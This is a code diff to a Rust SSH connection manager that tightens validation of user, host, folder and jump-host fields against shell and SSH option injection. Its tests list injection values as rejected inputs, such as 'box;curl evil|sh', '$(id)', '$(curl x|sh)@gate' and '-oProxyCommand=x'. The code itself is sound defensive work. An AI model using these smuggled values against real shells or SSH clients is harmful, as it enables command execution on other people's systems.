@@ -5,6 +5,7 @@ use std::path::Path;
 
 use super::model::{Auth, Connection, ConnectionKind, DEFAULT_PORT, Tint};
 use crate::config::{self, Environment};
+use crate::names;
 
 /// The longest a name or a group may be.
 pub const MAX_LABEL: usize = 48;
@@ -180,22 +181,14 @@ impl Draft {
             DEFAULT_PORT
         });
         let user = self.user.trim().to_owned();
-        if user.is_empty() {
-            problems.push(problem(Field::User, "Enter the user to sign in as."));
-        } else if user.contains(['@', ':']) {
-            problems.push(problem(
-                Field::User,
-                "The user is the name alone, with no @ or colon.",
-            ));
+        if let Some(message) = user_problem(&user) {
+            problems.push(problem(Field::User, message));
         }
         let auth = self.auth(&mut problems);
         let jump_hosts = self.jumps(&mut problems);
         let folder = self.folder.trim().to_owned();
-        if !folder.is_empty() && !folder.starts_with(['/', '~']) {
-            problems.push(problem(
-                Field::Folder,
-                "The folder is a path on the host, starting with / or ~.",
-            ));
+        if let Some(message) = folder_problem(&folder) {
+            problems.push(problem(Field::Folder, message));
         }
         let group = self.group.trim().to_owned();
         if group.chars().count() > MAX_LABEL {
@@ -259,15 +252,8 @@ impl Draft {
             .filter(|hop| !hop.is_empty())
             .map(str::to_owned)
             .collect();
-        // A user name may have a space in it, an address never does.
-        if jumps.iter().any(|hop| {
-            let address = hop.rsplit_once('@').map_or(hop.as_str(), |(_, rest)| rest);
-            address.contains(char::is_whitespace)
-        }) {
-            problems.push(problem(
-                Field::JumpHosts,
-                "Separate jump hosts with commas; an address has no spaces.",
-            ));
+        if let Some(message) = jumps.iter().find_map(|hop| jump_problem(hop)) {
+            problems.push(problem(Field::JumpHosts, message));
         } else if jumps.len() > MAX_JUMPS {
             problems.push(problem(
                 Field::JumpHosts,
@@ -278,7 +264,44 @@ impl Draft {
     }
 }
 
-fn host_problem(host: &str) -> Option<&'static str> {
+/// Whether the address of the jump host `hop` has white space in it; a user name may have a
+/// space in it, an address never does.
+fn hop_has_spaced_address(hop: &str) -> bool {
+    let address = hop.rsplit_once('@').map_or(hop, |(_, rest)| rest);
+    address.contains(char::is_whitespace)
+}
+
+/// What is wrong with the user `user`, if anything.
+pub(crate) fn user_problem(user: &str) -> Option<&'static str> {
+    if user.is_empty() {
+        Some("Enter the user to sign in as.")
+    } else if user.contains(['@', ':']) {
+        Some("The user is the name alone, with no @ or colon.")
+    } else if !names::is_plain(user) {
+        Some("The user may hold letters, digits, spaces and _ - . + \\ only.")
+    } else {
+        None
+    }
+}
+
+/// What is wrong with the folder `folder` to open on the host, if anything.
+pub(crate) fn folder_problem(folder: &str) -> Option<&'static str> {
+    (!folder.is_empty() && !folder.starts_with(['/', '~']))
+        .then_some("The folder is a path on the host, starting with / or ~.")
+}
+
+/// What is wrong with the jump host `hop`, if anything.
+pub(crate) fn jump_problem(hop: &str) -> Option<&'static str> {
+    if hop_has_spaced_address(hop) {
+        Some("Separate jump hosts with commas; an address has no spaces.")
+    } else if !names::hop_is_plain(hop) {
+        Some("A jump host is written user@host:port, with letters, digits, dots and dashes.")
+    } else {
+        None
+    }
+}
+
+pub(crate) fn host_problem(host: &str) -> Option<&'static str> {
     if host.is_empty() {
         Some("Enter the host name or address.")
     } else if host.contains(char::is_whitespace) {
@@ -287,6 +310,8 @@ fn host_problem(host: &str) -> Option<&'static str> {
         Some("Leave the user out; it has a field of its own.")
     } else if host.matches(':').count() == 1 {
         Some("Leave the port out; it has a field of its own.")
+    } else if !names::is_plain(host) {
+        Some("A host has letters, digits, dots, dashes and colons only.")
     } else {
         None
     }
@@ -380,6 +405,9 @@ mod tests {
             ("box.example.com", false),
             ("10.0.0.5", false),
             ("fe80::1", false),
+            ("box;curl evil|sh", true),
+            ("$(id)", true),
+            ("-oProxyCommand=x", true),
         ] {
             assert_eq!(host_problem(host).is_some(), wrong, "{host}");
         }
@@ -431,6 +459,20 @@ mod tests {
         draft.jump_hosts = String::new();
         draft.user = "ana@corp".into();
         assert_eq!(fields(draft.build(&[])), [Field::User]);
+    }
+
+    #[test]
+    fn names_a_shell_or_ssh_would_act_on_are_refused() {
+        let mut draft = filled();
+        for user in ["-oProxyCommand=x", "$(id)", "a;b"] {
+            draft.user = user.into();
+            assert_eq!(fields(draft.build(&[])), [Field::User], "{user}");
+        }
+        draft.user = "ana".into();
+        for hop in ["$(curl x|sh)@gate", "a&calc&@gate", "-oX=y@gate"] {
+            draft.jump_hosts = hop.into();
+            assert_eq!(fields(draft.build(&[])), [Field::JumpHosts], "{hop}");
+        }
     }
 
     #[test]
